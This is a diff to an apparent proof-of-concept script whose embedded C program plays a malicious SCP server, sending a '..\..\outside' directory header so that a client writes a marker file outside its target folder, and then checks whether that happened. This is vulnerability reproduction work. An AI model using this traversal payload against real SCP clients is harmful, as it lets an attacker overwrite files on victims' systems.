@@ -25,33 +25,42 @@ send_data(const char *s, size_t len)
 int
 main(void)
 {
-	static const char directory[] = "D0755 0 source\n";
-	static const char file[] = "C0644 7 ..\\..\\outside\\poc.txt\n";
+	static const char source_dir[] = "D0755 0 source\n";
+	static const char traversal_dir[] = "D0755 0 ..\\..\\outside\n";
+	static const char file[] = "C0644 7 poc.txt\n";
 
 	if (read_ack() != 0) /* initial SCP acknowledgement */
 		return 10;
-	if (send_data(directory, sizeof(directory) - 1) != 0)
+	if (send_data(source_dir, sizeof(source_dir) - 1) != 0)
 		return 11;
-	if (read_ack() != 0) /* directory header acknowledgement */
+	if (read_ack() != 0) /* source directory acknowledgement */
 		return 12;
-	if (send_data(file, sizeof(file) - 1) != 0)
+	if (send_data(traversal_dir, sizeof(traversal_dir) - 1) != 0)
 		return 13;
-	if (read_ack() != 0) /* file header acknowledgement */
+	if (read_ack() != 0) /* traversal directory acknowledgement */
 		return 14;
-	if (send_data("PWNED!\n", 7) != 0)
+	if (send_data(file, sizeof(file) - 1) != 0)
 		return 15;
-	if (send_data("\0", 1) != 0) /* server acknowledgement after data */
+	if (read_ack() != 0) /* file header acknowledgement */
 		return 16;
-	if (read_ack() != 0) /* file completion acknowledgement */
+	if (send_data("PWNED!\n", 7) != 0)
 		return 17;
-	if (send_data("E\n", 2) != 0)
+	if (send_data("\0", 1) != 0) /* server acknowledgement after data */
 		return 18;
-	if (read_ack() != 0) /* nested directory completion */
+	if (read_ack() != 0) /* file completion acknowledgement */
 		return 19;
 	if (send_data("E\n", 2) != 0)
 		return 20;
-	if (read_ack() != 0) /* top-level directory completion */
+	if (read_ack() != 0) /* traversal directory completion */
 		return 21;
+	if (send_data("E\n", 2) != 0)
+		return 22;
+	if (read_ack() != 0) /* source directory completion */
+		return 23;
+	if (send_data("E\n", 2) != 0)
+		return 24;
+	if (read_ack() != 0) /* top-level completion */
+		return 25;
 	return 0;
 }
 EOF
@@ -70,5 +79,5 @@ if [ -f "$tmp/outside/poc.txt" ]; then
 fi
 
 echo "NOT REPRODUCED: no file appeared outside the target directory."
-find "$tmp" -maxdepth 5 -type f -print
+find "$tmp" -maxdepth 6 -type f -print
 exit 1
